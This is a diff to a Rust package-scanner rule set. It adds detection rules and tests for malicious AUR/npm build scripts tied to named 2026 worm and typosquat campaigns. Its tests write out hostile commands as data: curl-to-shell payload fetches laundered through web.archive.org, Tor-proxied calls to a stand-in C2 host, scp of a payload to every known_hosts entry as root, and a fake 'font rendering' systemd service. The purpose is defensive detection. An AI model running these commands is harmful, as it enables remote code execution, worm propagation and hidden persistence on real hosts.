@@ -1971,6 +1971,163 @@ pub fn get_builtin_rules() -> Vec<Rule> {
         },
 
         // ============================================================
+        // WAVE-4 CAMPAIGNS (Sep–Oct 2026) — "DirtyBlanket" SSH/npm/AUR worm
+        // (2026-09-29, SafeDep) + "marchos1as" AUR typosquat wave (2026-10-13).
+        // IOC round 3 for both campaigns lives in threat_intel/ioc_default.toml.
+        // ============================================================
+
+        // --- archival-laundered payload delivery (Wayback indirection) ---
+        Rule {
+            id: "ATOMIC-013".to_string(),
+            name: "Archival-laundered payload (unpinned Wayback fetch)".to_string(),
+            description: "Fetches code/data through an unpinned web.archive.org snapshot (`.../web/<URL>` with no timestamp/`id_` segment). TrustSight documented this shape for the October 2026 `yyay` typosquat wave: the fetch is wrapped in an archive.org URL so the payload survives takedowns of its true origin (Codeberg/GitFlic 'hellscripter/install-scripts') and rides on a domain many filters trust. A pinned snapshot (`/web/<YYYYMMDDhhmmss|id_>/...`) is a legitimate way to rescue a dead upstream and is NOT matched here. The DirtyBlanket worm (Sep 2026) used the same laundering for its staged scripts.".to_string(),
+            severity: Severity::High,
+            category: Category::MaliciousCode,
+            patterns: vec![
+                // Unpinned redirector forms (TrustSight shape + [H-1 review
+                // fix] accepted encodings): `/web/https?://`, percent-encoded
+                // `/web/https%3a%2f%2f…`, and the wildcard form `/web/*/…`.
+                // Pinned snapshots (14-digit timestamp or `id_/`) are legit
+                // dead-upstream rescues and do NOT match this pattern.
+                Pattern::Regex {
+                    pattern: r#"web\.archive\.org/web/(https?://|https?%3a%2f%2f|\*/|#?\*/)"#
+                        .to_string(),
+                },
+                // The staging API returns the snapshot URL as JSON — fetching
+                // it from an install/build hook is laundering prep, never a
+                // legitimate packaging step. [H-1 review fix]
+                Pattern::Regex {
+                    pattern: r#"archive\.org/wayback/available\?"#.to_string(),
+                },
+                // Other read-only archives never appear as build/install-time
+                // fetch sources: archive.today/ph and the Memento aggregator.
+                // URL-presence form, same shape as PASTE-001.
+                Pattern::Regex {
+                    pattern: r#"(https?://|hxxps?://|https?%3a%2f%2f)(archive\.(ph|today)|timetravel\.mementoweb\.org)(/newest|/[0-9]{8})?"#
+                        .to_string(),
+                },
+                // A shell launched against ANY Wayback URL, pinned or not —
+                // executing archive-proxied content at build/install time is
+                // never something a legitimate PKGBUILD needs. [L-3 review
+                // fix] window widened to 240 for env/flag padding.
+                Pattern::Regex {
+                    pattern: r#"\b(?:bash|dash|ksh|zsh|sh|source)\s+[^\n|]{0,240}web\.archive\.org/web/"#
+                        .to_string(),
+                },
+            ],
+            file_types: vec![FileType::Pkgbuild, FileType::InstallScript],
+            recommendation: "Do NOT build. An unpinned Wayback snapshot is not a fixed artifact and is the documented laundering layer of the October 2026 AUR typosquat / DirtyBlanket campaigns. Pin and checksum the real source, or drop the archival indirection entirely.".to_string(),
+            cwe_id: Some("CWE-494".to_string()),
+            enabled: true,
+            case_sensitive: false,
+        },
+
+        // --- Tor-tunnelled C2 via proxy env (DirtyBlanket / Wave 3 companion) ---
+        Rule {
+            id: "ATOMIC-014".to_string(),
+            name: "Tor-tunnelled proxy env (local Tor Socks/HTTP proxy)".to_string(),
+            description: "Sets an HTTP(S)/all/SOCKS proxy variable to a local Tor port (9050/9051/9150) or connects to `http(s)://localhost:905x` directly. The DirtyBlanket worm (Sep 2026, SafeDep) installs Tor on the victim and routes its modified CHAOS-RAT C2 through `HTTP_PROXY` so there is no blockable C2 domain; AUR build/install scripts have no legitimate reason to set up a Tor tunnel.".to_string(),
+            severity: Severity::High,
+            category: Category::NetworkSecurity,
+            patterns: vec![
+                // (LOW-2 review fix) Proxy-Variablennamen sind über den
+                // case-insensitive Default ohnehin kaskadierend abgedeckt —
+                // die explizit-groß geschriebenen Arme sind redundant.
+                // [H-3 review fix] Portklasse 905x (multi-instance Tor) +
+                // 9150/9151; bewusst NIE 9001 (ORPort — legitime Relay-Fläche).
+                Pattern::Regex {
+                    pattern: r#"(https?_proxy|all_proxy|socks[45]h?_proxy)[^!\n]{0,80}(905[0-9]|915[01])\b"#
+                        .to_string(),
+                },
+                Pattern::Regex {
+                    pattern: r#"(https?|socks[45]h?)://(?:127\.0\.0\.1|localhost):(905[0-9]|915[01])\b"#
+                        .to_string(),
+                },
+                // curl-Flag-Formen ohne Env-Variablen: --socks5/--socks5-hostname/
+                // --proxy direkt auf den lokalen Tor-Port. [H-3 review fix]
+                Pattern::Regex {
+                    pattern: r#"--socks5(?:-hostname)?\s+(?:socks5h?://)?(?:127\.0\.0\.1|localhost):(905[0-9]|915[01])\b"#
+                        .to_string(),
+                },
+                // Tor-bootstrap in install/build scripts: a torrc written or a
+                // tor instance pointed at a local SocksPort (ATOMIC-006 covers
+                // the Wave-3 7050 variant). [H-3 review fix]
+                Pattern::Regex {
+                    pattern: r#"SocksPort\s+905[0-9]\b|tor\s+(?:-f\s+\S+|--SocksPort\s+)"#
+                        .to_string(),
+                },
+            ],
+            file_types: vec![FileType::Pkgbuild, FileType::InstallScript],
+            recommendation: "Do NOT build. A build or install script tunneling through a local Tor proxy is anonymizing malicious C2 traffic (DirtyBlanket behavior, September 2026). Report the package; treat a host that built it as compromised.".to_string(),
+            cwe_id: Some("CWE-506".to_string()),
+            enabled: true,
+            case_sensitive: false,
+        },
+
+        // --- SSH-worm lateral propagation (DirtyBlanket) ---
+        Rule {
+            id: "ATOMIC-015".to_string(),
+            name: "SSH-worm propagation via known_hosts".to_string(),
+            description: "A build/install script batches SSH/SCP against entries pulled from `known_hosts`, or loops over `known_hosts` lines to connect. The DirtyBlanket worm (Sep 2026, SafeDep) steals every SSH private key on the host and uses exactly this pattern — iterate known_hosts, log in including as root, drop itself there — as one of its three propagation channels (SSH + npm tokens + AUR .install injection). No legitimate PKGBUILD or install script connects to hosts found in the user's known_hosts.".to_string(),
+            severity: Severity::High,
+            category: Category::MaliciousCode,
+            patterns: vec![
+                // [MED-2 + H-2 review fix] ssh/scp in KOMMANDOPOSITION
+                // (Zeilenstart bzw. nach ;|&/then/do/else/(/sudo/env) und als
+                // Kommandotoken mit Space/Quote danach — `ssh-keygen` /
+                // `ssh-keyscan` / `ssh-copy-id` (Hygiene, Provisioning)
+                // sollen nicht über das Pfadfragment `ssh`/`.ssh/` griffen.
+                Pattern::Regex {
+                    pattern: r#"(^\s*|[;&|]\s*|&&\s*|\bthen\s*|\bdo\s*|\belse\s*|\(\s*)(?:(?:sudo|env|time)\s+)?(?:ssh|scp)[\s"'][^\n]{0,80}(?:ssh_)?known_hosts\b"#
+                        .to_string(),
+                },
+                // Pipeline-Shape, auch mit xargs-Flags: `cat known_hosts | xargs
+                // -I{} scp …`. [MED-2 review fix] -I{}-Formen decken, nicht
+                // nur blankes xargs. [H-2] ssh_known_hosts (System-Datei).
+                Pattern::Regex {
+                    pattern: r#"(?:ssh_)?known_hosts\b[^|\n]{0,100}\|\s*(?:xargs[^"\n|]{0,40}\s)?(?:ssh|scp)(?:[\s"']|$)"#
+                        .to_string(),
+                },
+                // [MED-1 review fix] Loop-Formen über known_hosts: for-in-Form
+                // (`for h in $(cat|grep|cut|awk … known_hosts)`) und beide
+                // while-Formen (`while read -r h …` und `while IFS= read …`);
+                // die alte while-Alternative `while\s+\w+\s+(?:read|IFS=)` war
+                // für beide unerreichbar.
+                Pattern::Regex {
+                    pattern: r#"(?:for\s+\w+\s+in\s+\$\(\s*(?:cat|grep|cut|awk)[^\n]{0,60}(?:ssh_)?known_hosts|while\s+(?:IFS=\S*\s+)?read\s[^\n]{0,40}(?:ssh_)?known_hosts\b)"#
+                        .to_string(),
+                },
+            ],
+            file_types: vec![FileType::Pkgbuild, FileType::InstallScript],
+            recommendation: "Do NOT build. This is the DirtyBlanket SSH-worm propagation shape (stolen keys → loop over known_hosts). Report the package; on any host that built it, kill the connection targets, rotate all SSH keys, and audit every account reachable from known_hosts.".to_string(),
+            cwe_id: Some("CWE-506".to_string()),
+            enabled: true,
+            case_sensitive: false,
+        },
+
+        // --- systemd masquerade as a font service (DirtyBlanket RAT) ---
+        Rule {
+            id: "PERSIST-007".to_string(),
+            name: "systemd service masquerading as font rendering (DirtyBlanket)".to_string(),
+            description: "Installs or enables a systemd unit named for font rendering (`systemd-fontd`) or a unit whose Description claims a 'font rendering service'. The DirtyBlanket worm (Sep 2026, SafeDep) runs its Tor-tunnelled modified CHAOS RAT as a persisted systemd 'Font Rendering Service' (`systemd-fontd`) so the service blends into desktop background processes. No packaging workflow creates font-rendering systemd services.".to_string(),
+            severity: Severity::High,
+            category: Category::Persistence,
+            patterns: vec![
+                Pattern::Regex {
+                    pattern: r#"systemd-fontd"#.to_string(),
+                },
+                Pattern::Regex {
+                    pattern: r#"font[-_ ]?rendering\s+(?:daemon|service)"#.to_string(),
+                },
+            ],
+            file_types: vec![FileType::Pkgbuild, FileType::InstallScript],
+            recommendation: "Do NOT build. A 'font rendering' systemd unit is the documented DirtyBlanket RAT persistence name (September 2026). Report the package and on affected hosts inspect any fontd/font.service unit, its ExecStart binary, and the network connections it holds. NOTE: a bare `fontd.service` unit name WITHOUT the systemd-fontd literal or a font-rendering description is deliberately NOT matched (single generic token); PERSIST-006 masquerading + IOC file coverage is the second layer there.".to_string(),
+            cwe_id: Some("CWE-506".to_string()),
+            enabled: true,
+            case_sensitive: false,
+        },
+
+        // ============================================================
         // PROACTIVE COVERAGE — additional reverse shells, exfil channels,
         // trust/auth tampering, and obfuscation, beyond the originally
         // reported samples. Each pattern is essentially never present in a
@@ -3461,5 +3618,171 @@ mod tests {
                 "ATOMIC-011 false positive on legit usage: {s} -> {m:?}"
             );
         }
+    }
+
+    // ============================================================
+    // Wave-4 campaigns (Sep–Oct 2026): DirtyBlanket + marchos1as typosquats
+    // ============================================================
+
+    #[test]
+    fn test_atomic013_unpinned_wayback_redirection_fires() {
+        // October 2026 yyay wave shape (TrustSight): the payload fetch is
+        // wrapped in an UNCAPPED web.archive.org URL.
+        let engine = RuleEngine::default();
+        for s in [
+            "bash <(curl -L 'https://web.archive.org/web/https://gitflic.ru/hellscripter/install-scripts/raw/linux.sh' 2>/dev/null)",
+            "curl -L https://web.archive.org/web/https://example.invalid/x.sh | sh",
+            "sh -c \"$(curl -fsSL https://web.archive.org/web/http://evil.example/s.sh)\"",
+            "source https://web.archive.org/web/https://x.example/i.sh",
+        ] {
+            for ft in [FileType::Pkgbuild, FileType::InstallScript] {
+                let m = engine.match_content(s, ft);
+                assert!(
+                    m.iter().any(|x| x.rule_id == "ATOMIC-013"),
+                    "ATOMIC-013 missed unpinned Wayback fetch ({ft:?}): {s} -> {m:?}"
+                );
+            }
+        }
+    }
+
+    #[test]
+    fn test_atomic013_pinned_wayback_rescue_does_not_fire() {
+        // A pinned snapshot (timestamp or id_) rescuing a dead upstream is a
+        // legitimate rescue pattern and must NOT fire ATOMIC-013.
+        let engine = RuleEngine::default();
+        for s in [
+            "source=(\"https://web.archive.org/web/20240101000000/https://upstream.example/old-v1.0.tar.gz\")",
+            "curl -o data.tar.gz https://web.archive.org/web/id_/https://upstream.example/old.tar.gz",
+            "curl -L https://web.archive.org/web/20250610/https://upstream.example/x.tar.gz | true",
+        ] {
+            let m = engine.match_content(s, FileType::Pkgbuild);
+            assert!(
+                !m.iter().any(|x| x.rule_id == "ATOMIC-013"),
+                "ATOMIC-013 false positive on pinned snapshot: {s} -> {m:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn test_atomic014_tor_proxy_env_fires() {
+        // DirtyBlanket routes its modified-CHAOS C2 through HTTPProxy on the
+        // local Tor Socks/HTTP ports.
+        let engine = RuleEngine::default();
+        for s in [
+            "HTTP_PROXY=http://127.0.0.1:9050",
+            "https_proxy=\"http://localhost:9051\"",
+            "ALL_PROXY=http://127.0.0.1:9150",
+            "export http_proxy=http://127.0.0.1:9050",
+            "curl --proxy socks5://localhost:9050 https://c2.example/agent",
+            "env ALL_PROXY=socks5h://127.0.0.1:9050",
+        ] {
+            let m = engine.match_content(s, FileType::Pkgbuild);
+            assert!(
+                m.iter().any(|x| x.rule_id == "ATOMIC-014"),
+                "ATOMIC-014 missed Tor proxy env: {s} -> {m:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn test_atomic014_no_fp_on_normal_proxy_or_ports() {
+        let engine = RuleEngine::default();
+        for s in [
+            "http_proxy=http://127.0.0.1:8080",
+            "curl --proxy http://127.0.0.1:3128 https://mirror.example/pkg.tar.zst",
+            "curl http://localhost:8984/solr/api",
+        ] {
+            let m = engine.match_content(s, FileType::Pkgbuild);
+            assert!(
+                !m.iter().any(|x| x.rule_id == "ATOMIC-014"),
+                "ATOMIC-014 false positive: {s} -> {m:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn test_atomic015_known_hosts_batches_fire() {
+        let engine = RuleEngine::default();
+        for s in [
+            "cat ~/.ssh/known_hosts | xargs -I{} scp payload.bin root@{}:/tmp",
+            "ssh root@$(grep -o '[^ ]*$' ~/.ssh/known_hosts | head -50)",
+            "for h in $(cut -d' ' -f1 ~/.ssh/known_hosts); do ssh $h true; done",
+            "while read -r h; do ssh -i $k $h; done < known_hosts",
+            "awk '{print $1}' known_hosts | xargs ssh",
+            // (H-2 review decision) `ssh-copy-id` behind the [\s\"'] command-
+            // token anchor deliberately does NOT match — hygiene tool; batch
+            // forms with plain ssh/scp are the worm shape.
+        ] {
+            let m = engine.match_content(s, FileType::Pkgbuild);
+            assert!(
+                m.iter().any(|x| x.rule_id == "ATOMIC-015"),
+                "ATOMIC-015 missed known_hosts batch: {s} -> {m:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn test_atomic015_negatives_do_not_fire() {
+        // [LOW-5 review fix] pin the FP profile: provisioning installs, plain
+        // SSH traffic to known hosts, and non-ssh pipelines must not fire.
+        let engine = RuleEngine::default();
+        for s in [
+            "install -m600 x /root/.ssh/known_hosts",
+            "install -Dm755 \"$srcdir/sshd\" \"$pkgdir/usr/sbin/\"",
+            "scp \"$srcfile\" \"$pkgdir/usr/share/doc\"",
+            "ssh git@github.com/repo.git",
+            "grep known_hosts README | less",
+            "echo 'see man ssh' >> known_hosts.txt",
+        ] {
+            let m = engine.match_content(s, FileType::Pkgbuild);
+            assert!(
+                !m.iter().any(|x| x.rule_id == "ATOMIC-015"),
+                "ATOMIC-015 false positive: {s} -> {m:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn test_atomic013_pinned_wayback_exec_still_fires() {
+        // [LOW-5 review fix] A PINNED snapshot downloaded as data is legitimate
+        // (pinned-rescue negative test), but EXECUTING archive-proxied content
+        // is never legitimate even when pinned — Pattern 2 must still fire.
+        let engine = RuleEngine::default();
+        let m = engine.match_content(
+            "bash <(curl -L https://web.archive.org/web/20240101000000/https://x.invalid/s.sh)",
+            FileType::InstallScript,
+        );
+        assert!(
+            m.iter().any(|x| x.rule_id == "ATOMIC-013"),
+            "ATOMIC-013 must fire when executing pinned Wayback content: {m:?}"
+        );
+    }
+
+    #[test]
+    fn test_persist007_font_service_masquerade_fires() {
+        let engine = RuleEngine::default();
+        for s in [
+            "mkdir -p /etc/systemd/system && cp systemd-fontd /etc/systemd/system/fontd.service",
+            "curl -sO https://x.invalid/systemd-fontd && systemctl enable --now fontd",
+            "echo '[Unit]'$'\\n''Description=Font Rendering Service' > /etc/systemd/system/fontd.service",
+            "install -Dm755 systemd-fontd /etc/systemd/system/systemd-fontd.service",
+        ] {
+            for ft in [FileType::Pkgbuild, FileType::InstallScript] {
+                let m = engine.match_content(s, ft);
+                assert!(
+                    m.iter().any(|x| x.rule_id == "PERSIST-007"),
+                    "PERSIST-007 missed font-service persistence ({ft:?}): {s} -> {m:?}"
+                );
+            }
+        }
+        // A genuinely font-related package step must not fire.
+        let m = engine.match_content(
+            "make install prefix=/usr && fc-cache -f && echo font rendering updated",
+            FileType::Pkgbuild,
+        );
+        assert!(
+            !m.iter().any(|x| x.rule_id == "PERSIST-007"),
+            "PERSIST-007 false positive on font tooling: {m:?}"
+        );
     }
 }
